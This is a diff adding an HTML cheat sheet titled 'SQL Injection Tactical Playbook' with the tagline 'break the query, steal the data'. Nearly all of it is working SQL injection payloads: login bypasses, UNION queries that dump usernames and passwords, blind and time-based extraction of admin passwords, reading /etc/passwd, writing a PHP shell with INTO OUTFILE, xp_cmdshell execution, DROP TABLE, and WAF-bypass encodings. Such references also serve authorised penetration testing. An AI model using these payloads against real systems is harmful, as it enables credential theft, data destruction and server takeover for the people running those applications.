@@ -1,0 +1,707 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SQL INJECTION TACTICAL PLAYBOOK - PURE HUNTING</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: #0a0c0f;
+            font-family: 'Courier New', 'Fira Code', monospace;
+            color: #d4d4d4;
+            line-height: 1.5;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            border: 1px solid #2a2a2a;
+        }
+        
+        .header {
+            background: #000000;
+            padding: 20px;
+            border-bottom: 3px solid #4ec9b0; /* Teal for SQL */
+        }
+        
+        .header h1 {
+            color: #4ec9b0;
+            font-size: 2.2em;
+            letter-spacing: -1px;
+        }
+        
+        .header .sub {
+            color: #666;
+            font-size: 0.9em;
+        }
+        
+        .grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 1px;
+            background: #1a1a1a;
+        }
+        
+        .panel {
+            background: #0f0f0f;
+            padding: 20px;
+            border: 1px solid #2a2a2a;
+        }
+        
+        .panel h2 {
+            color: #4ec9b0; /* Teal for SQL */
+            font-size: 1.3em;
+            margin-bottom: 15px;
+            border-bottom: 1px solid #333;
+            padding-bottom: 5px;
+        }
+        
+        .panel h3 {
+            color: #ffaa00;
+            font-size: 1.1em;
+            margin: 15px 0 8px 0;
+        }
+        
+        .list {
+            list-style: none;
+        }
+        
+        .list li {
+            padding: 4px 0 4px 20px;
+            position: relative;
+            font-size: 0.9em;
+            color: #ccc;
+        }
+        
+        .list li:before {
+            content: "›";
+            color: #4ec9b0; /* Teal for SQL */
+            position: absolute;
+            left: 5px;
+        }
+        
+        .param-cloud {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 6px;
+            margin: 10px 0;
+        }
+        
+        .param {
+            background: #1a1a1a;
+            color: #ffaa00;
+            padding: 3px 8px;
+            font-size: 0.8em;
+            border: 1px solid #333;
+            font-family: monospace;
+        }
+        
+        .code {
+            background: #000000;
+            padding: 12px;
+            border-left: 3px solid #4ec9b0; /* Teal for SQL */
+            font-family: 'Courier New', monospace;
+            font-size: 0.85em;
+            color: #a0ffa0;
+            margin: 10px 0;
+            white-space: pre-wrap;
+            border-radius: 0;
+        }
+        
+        .sign {
+            background: #001a1a; /* Dark teal tint */
+            border-left: 3px solid #4ec9b0;
+            padding: 10px;
+            margin: 8px 0;
+            font-size: 0.9em;
+        }
+        
+        .step {
+            background: #111111;
+            padding: 10px;
+            margin: 8px 0;
+            border-left: 3px solid #ffaa00;
+            counter-increment: step-counter;
+        }
+        
+        .step:before {
+            content: counter(step-counter) ". ";
+            color: #ffaa00;
+            font-weight: bold;
+            margin-right: 5px;
+        }
+        
+        .two-col {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+        }
+        
+        .footer {
+            background: #000;
+            padding: 15px;
+            text-align: center;
+            border-top: 1px solid #333;
+            color: #666;
+            font-size: 0.8em;
+        }
+        
+        hr {
+            border: none;
+            border-top: 1px solid #333;
+            margin: 15px 0;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>💉 SQL INJECTION TACTICAL PLAYBOOK 💉</h1>
+            <div class="sub">pure hunting edition | break the query | steal the data</div>
+        </div>
+        
+        <!-- ROW 1: WHERE TO LOOK & PAYLOADS -->
+        <div class="grid">
+            <div class="panel">
+                <h2>📍 INJECTION POINTS</h2>
+                <div class="param-cloud">
+                    <span class="param">GET params</span>
+                    <span class="param">POST data</span>
+                    <span class="param">JSON values</span>
+                    <span class="param">Headers</span>
+                    <span class="param">Cookies</span>
+                    <span class="param">User-Agent</span>
+                    <span class="param">Referer</span>
+                    <span class="param">X-Forwarded-For</span>
+                    <span class="param">File names</span>
+                    <span class="param">Sort fields</span>
+                    <span class="param">Search boxes</span>
+                    <span class="param">Login forms</span>
+                    <span class="param">Registration</span>
+                    <span class="param">Password reset</span>
+                    <span class="param">API filters</span>
+                </div>
+                
+                <h3 style="margin-top: 20px;">📌 HIGH-RISK PARAMETERS</h3>
+                <div class="param-cloud">
+                    <span class="param">id</span> <span class="param">user_id</span> <span class="param">page</span>
+                    <span class="param">sort</span> <span class="param">order</span> <span class="param">filter</span>
+                    <span class="param">search</span> <span class="param">q</span> <span class="param">category</span>
+                    <span class="param">product_id</span> <span class="param">post_id</span> <span class="param">tab</span>
+                    <span class="param">limit</span> <span class="param">offset</span> <span class="param">username</span>
+                    <span class="param">email</span> <span class="param">password</span> <span class="param">token</span>
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>🔍 DETECTION PROBES (CLASSIC)</h2>
+                <ul class="list">
+                    <li><strong>'</strong> (single quote) -> error / no results</li>
+                    <li><strong>\"</strong> (double quote) -> error</li>
+                    <li><strong>1' or '1'='1</strong> -> returns all rows</li>
+                    <li><strong>1' and '1'='2</strong> -> returns nothing (boolean)</li>
+                    <li><strong>1' order by 1--</strong> -> check for column count</li>
+                    <li><strong>1' union select null--</strong> -> version detection</li>
+                    <li><strong>1' sleep(5)--</strong> -> time delay (blind)</li>
+                    <li><strong>1' and 1=1--</strong> vs <strong>1' and 1=2--</strong></li>
+                    <li><strong>'; exec xp_cmdshell--</strong> (MSSQL)</li>
+                    <li><strong>1' having 1=1--</strong> -> group by errors</li>
+                    <li><strong>1' group by 1--</strong> -> column mismatch</li>
+                </ul>
+            </div>
+            
+            <div class="panel">
+                <h2>🎯 DATABASE FINGERPRINTING</h2>
+                <div class="code">
+-- MySQL
+' and version() like '%mysql%'--
+' and @@version like '%mysql%'--
+
+-- MSSQL
+' and @@version like '%microsoft%'--
+'; select @@version--
+
+-- Oracle
+' and (select banner from v$version) like '%oracle%'--
+' union select null from dual--
+
+-- PostgreSQL
+' and version() like '%postgres%'--
+' union select null,version()--
+
+-- SQLite
+' and sqlite_version() like '%'--
+' union select sqlite_version()--
+                </div>
+            </div>
+        </div>
+        
+        <!-- ROW 2: SIGNS & TESTING STEPS -->
+        <div class="grid">
+            <div class="panel">
+                <h2>🚩 SIGNS OF SQLI</h2>
+                
+                <div class="sign">
+                    <strong>Database error messages</strong> on screen: "You have an error in your SQL syntax..."
+                </div>
+                
+                <div class="sign">
+                    <strong>Page content changes</strong> between '1' and '1' and '1'='2'
+                </div>
+                
+                <div class="sign">
+                    <strong>Response time delays</strong> when injecting sleep/pause commands
+                </div>
+                
+                <div class="sign">
+                    <strong>Different HTTP status codes</strong> (200 vs 500) for probe payloads
+                </div>
+                
+                <div class="sign">
+                    <strong>Stripped or escaped quotes</strong> in reflected input
+                </div>
+                
+                <div class="sign">
+                    <strong>Stack traces</strong> mentioning SQL, JDBC, MySQL, etc.
+                </div>
+                
+                <div class="sign">
+                    <strong>Partial data disclosure</strong> when using boolean conditions
+                </div>
+                
+                <div class="sign">
+                    <strong>Login bypass</strong> with ' or 1=1--
+                </div>
+                
+                <div class="sign">
+                    <strong>WAF block pages</strong> (could mean they detected a probe)
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>📋 TESTING STEPS</h2>
+                
+                <div style="counter-reset: step-counter;">
+                    <div class="step">Inject a single quote <strong>'</strong> into every parameter. Note errors, blanks, or changes.</div>
+                    <div class="step">Use boolean logic: <strong>?id=1' and '1'='1</strong> vs <strong>?id=1' and '1'='2</strong> – does content differ?</div>
+                    <div class="step">Try stacking with <strong>; --</strong> to see if multiple queries execute.</div>
+                    <div class="step">Test for time-based blind: <strong>1' OR sleep(5)--</strong> (MySQL) or <strong>1'; WAITFOR DELAY '00:00:05'--</strong> (MSSQL).</div>
+                    <div class="step">Determine column count with <strong>ORDER BY</strong> (increment until error).</div>
+                    <div class="step">Use <strong>UNION SELECT</strong> with matching columns to extract data.</div>
+                    <div class="step">Check for error-based extraction (e.g., <strong>updatexml()</strong> in MySQL).</div>
+                    <div class="step">Test headers like <strong>User-Agent</strong> and <strong>X-Forwarded-For</strong> with probes.</div>
+                    <div class="step">Try <strong>out-of-band</strong> techniques (DNS lookup) if applicable.</div>
+                    <div class="step">If JSON API, inject in string values: <strong>{"user": "admin'--"}</strong></div>
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>⚡ QUICK TEST SEQUENCE</h2>
+                
+                <div class="code">
+# Found numeric param:
+GET /product?id=1
+
+# Test immediately:
+/product?id=1'                # error?
+/product?id=1 and 1=1--       # same as normal?
+/product?id=1 and 1=2--       # changed/empty?
+/product?id=1 order by 10--    # error?
+/product?id=1 union select 1,2,3--  # do numbers appear?
+
+# Found string param:
+GET /user?name=john
+
+# Test:
+/user?name=john'              # error?
+/user?name=john' or '1'='1    # shows all users?
+/user?name=john' and '1'='2   # no results?
+/user?name=john' union select 1,2,3--  # union?
+
+# Blind test:
+/product?id=1' OR sleep(3)--
+# Did response take 3+ seconds?
+                </div>
+            </div>
+        </div>
+        
+        <!-- ROW 3: TECHNIQUES -->
+        <div class="grid">
+            <div class="panel">
+                <h2>🔧 UNION-BASED EXTRACTION</h2>
+                
+                <h3>Find Column Count</h3>
+                <div class="code">
+1' ORDER BY 1--  (200 OK)
+1' ORDER BY 2--  (200 OK)
+1' ORDER BY 3--  (200 OK)
+1' ORDER BY 4--  (ERROR/500) -> 3 columns
+                </div>
+                
+                <h3>Find Visible Columns</h3>
+                <div class="code">
+1' UNION SELECT 1,2,3--
+# Look for numbers 1,2,3 in page output
+                </div>
+                
+                <h3>Extract Data (MySQL)</h3>
+                <div class="code">
+1' UNION SELECT 1,table_name,3 FROM information_schema.tables--
+1' UNION SELECT 1,column_name,3 FROM information_schema.columns WHERE table_name='users'--
+1' UNION SELECT 1,concat(username,':',password),3 FROM users--
+
+# File reading (if privs)
+1' UNION SELECT 1,load_file('/etc/passwd'),3--
+                </div>
+                
+                <h3>Oracle</h3>
+                <div class="code">
+' UNION SELECT null,table_name FROM all_tables--
+' UNION SELECT null,column_name FROM all_tab_columns WHERE table_name='USERS'--
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>⏱️ BLIND TECHNIQUES</h2>
+                
+                <div class="code">
+# Boolean Blind
+1' AND (SELECT 'a' FROM users WHERE username='admin' LIMIT 1)='a'--
+# If page loads normal -> condition true
+# If page different -> false
+
+# Time Blind (MySQL)
+1' AND IF(SUBSTRING((SELECT password FROM users WHERE username='admin'),1,1)='a', SLEEP(5), 0)--
+
+# Extract char by char (ASCII)
+1' AND (SELECT ASCII(SUBSTRING(password,1,1)) FROM users WHERE username='admin') > 100 --
+# > 100? if delay/success -> true
+
+# Conditional errors (MySQL)
+1' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT((SELECT password FROM users LIMIT 1), FLOOR(RAND(0)*2)) x FROM information_schema.tables GROUP BY x) y)--
+# Forces duplicate key error with data
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>⛓️ SECOND-ORDER SQLI</h2>
+                
+                <div class="code">
+# Inject in one place, trigger in another
+
+# Step 1: Register with malicious name
+POST /register
+username=admin'--
+
+# Step 2: Later, app uses username in query
+GET /profile
+SELECT * FROM posts WHERE author='admin'--'
+
+# Your payload now executes!
+# Look for:
+- Profile updates
+- Password changes
+- Contact forms
+- Review systems
+- Any stored data later used in SQL
+                </div>
+            </div>
+        </div>
+        
+        <!-- ROW 4: DATABASE-SPECIFIC -->
+        <div class="grid">
+            <div class="panel">
+                <h2>🐬 MySQL Specific</h2>
+                
+                <div class="code">
+# Comments:
+-- (space), #, /* */
+
+# Info schema:
+information_schema.tables
+information_schema.columns
+
+# Version:
+@@version, version()
+
+# Current user:
+user(), database()
+
+# File access:
+LOAD_FILE('/etc/passwd')
+INTO OUTFILE '/var/www/shell.php'
+
+# Concatenation:
+concat(), concat_ws(), group_concat()
+
+# Conditional:
+if(condition,true,false)
+
+# Time delay:
+sleep(5), benchmark(1000000,md5('a'))
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2> Microsoft SQL Server</h2>
+                
+                <div class="code">
+# Comments:
+--, /* */
+
+# Version:
+@@version
+
+# Current user:
+SUSER_NAME(), USER_NAME()
+
+# Database:
+DB_NAME()
+
+# Tables:
+SELECT * FROM sysobjects WHERE xtype='U'
+SELECT * FROM information_schema.tables
+
+# Columns:
+SELECT * FROM syscolumns WHERE id=OBJECT_ID('users')
+
+# Stacked queries (supported):
+'; exec xp_cmdshell 'whoami'--
+
+# Time delay:
+WAITFOR DELAY '00:00:05'
+
+# Error-based:
+CONVERT(int, @@version)
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>🐘 PostgreSQL</h2>
+                
+                <div class="code">
+# Comments:
+--, /* */
+
+# Version:
+version()
+
+# Current user:
+current_user, user
+
+# Database:
+current_database()
+
+# Tables:
+SELECT table_name FROM information_schema.tables
+SELECT * FROM pg_tables
+
+# Columns:
+SELECT column_name FROM information_schema.columns WHERE table_name='users'
+
+# Stacked queries (supported):
+; DROP TABLE users--
+
+# Time delay:
+pg_sleep(5)
+
+# Error-based:
+1 AND (SELECT 1 FROM (SELECT COUNT(*), 1 FROM information_schema.tables GROUP BY 1 HAVING 1=1) AS x)--
+                </div>
+            </div>
+        </div>
+        
+        <!-- ROW 5: BYPASS & ENCODING -->
+        <div class="grid">
+            <div class="panel">
+                <h2>🔄 WAF BYPASS TECHNIQUES</h2>
+                
+                <div class="code">
+# Case changing
+SeLeCt * FrOm users
+
+# Comments inside
+U/**/SERS
+SELECT/*!*/FROM
+
+# URL Encoding
+%27 = '
+%20 = space
+%41 = A
+
+# Double URL encode
+%2527 = '
+
+# Hex encoding
+0x414243 = 'ABC'
+
+# Char() function
+CHAR(65,66,67) = 'ABC'
+
+# Whitespace variants
+%0A, %0C, %0D, %09, %A0
+
+# Scientific notation
+1e1 union select...
+
+# No spaces
+1'/**/union/**/select/**/1,2,3--
+
+# Alternative operators
+and = &&
+or = ||
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>🚫 403/401 BYPASS TESTS</h2>
+                
+                <div class="code">
+If WAF blocks your payload, try:
+
+# Parameter pollution
+?id=1&id=2' union select...
+?id=1' union select&id=2
+
+# HTTP Parameter Override
+POST /api
+Content: id=1' union select...
+Method override: PUT /api?id=1
+
+# JSON injection
+{"id": "1' union select..."}
+
+# Header injection
+X-Forwarded-For: 1' or '1'='1
+
+# Cookie injection
+Cookie: session=abc; user=1' or '1'='1
+
+# Encoding the whole payload
+%31%27%20%75%6e%69%6f%6e%20%73%65%6c%65%63%74...
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>📊 RESPONSE ANALYSIS</h2>
+                
+                <div class="code">
+What to look for:
+
+# Error messages
+"Warning: mysql_fetch_array()..."
+"Unclosed quotation mark"
+"Microsoft OLE DB Provider for SQL Server"
+
+# Content differences
+Normal page vs boolean true/false
+Extra data appearing on page
+Missing data
+
+# Response times
+<1 sec vs 5+ sec (time-based confirmed)
+
+# Status codes
+200 OK (vulnerable but masked)
+500 Internal Error (syntax error)
+404 Not Found (weird behavior)
+
+# Partial data leak
+Showing first user instead of requested
+Email addresses appearing in weird places
+
+# JSON responses
+{"error":"SQLSTATE[42000]..."}
+{"data":null} vs {"data":[...]}
+                </div>
+            </div>
+        </div>
+        
+        <!-- ROW 6: QUICK REFERENCE -->
+        <div class="grid">
+            <div class="panel">
+                <h2>⚡ 60-SECOND SQLI CHECK</h2>
+                
+                <div class="code">
+1. Pick any dynamic parameter
+   /page?id=2
+
+2. Add single quote
+   /page?id=2'
+   (error? blank? change?)
+
+3. Try boolean test
+   /page?id=2 and 1=1--  (same as original?)
+   /page?id=2 and 1=2--  (different?)
+
+4. If time-based possible:
+   /page?id=2' OR SLEEP(3)--
+
+5. Check login forms
+   user: admin' or 1=1--
+   pass: anything
+
+6. If any anomaly found:
+   - Determine columns (ORDER BY)
+   - Try UNION SELECT
+   - Extract database name
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>📋 DAILY HUNT CHECKLIST</h2>
+                
+                <div class="code">
+[ ] Every numeric param? Probe with '
+[ ] Every search box? Test with ' or 1=1--
+[ ] Every filter/sort? Try order by 100--
+[ ] Every login form? Try ' or 1=1--
+[ ] Every API endpoint? Inject in JSON
+[ ] Every header? Try X-Forwarded-For: '
+[ ] Every cookie? Try user=1'--
+[ ] Check response times for SLEEP probes
+[ ] Look for database errors in source
+[ ] Check for stacked query support (;)
+[ ] If authenticated, test all POST actions
+[ ] If file upload, test filename with '
+                </div>
+            </div>
+            
+            <div class="panel">
+                <h2>💣 CRITICAL SQLI PATTERNS</h2>
+                
+                <div class="code">
+MOST DANGEROUS:
+
+/login (POST)
+username=admin' or 1=1--
+
+/search?q=test' union select...
+
+/sort?order=id' DESC; drop table users--
+
+/api/users?filter=email:test' or '1'='1
+
+/profile/update (POST)
+firstname=John' where id=1; --
+
+/download?file=1' union select load_file('/etc/passwd'),2,3--
+
+/debug?dbg=1' and if(ascii(substring(version(),1,1))>50, sleep(5),0)--
+                </div>
+            </div>
+        </div>
+        
+        <div class="footer">
+            SQL INJECTION TACTICAL PLAYBOOK v1.0 | PURE HUNTING EDITION | BREAK THE QUERY, STEAL THE DATA
+        </div>
+    </div>
+</body>
+</html>
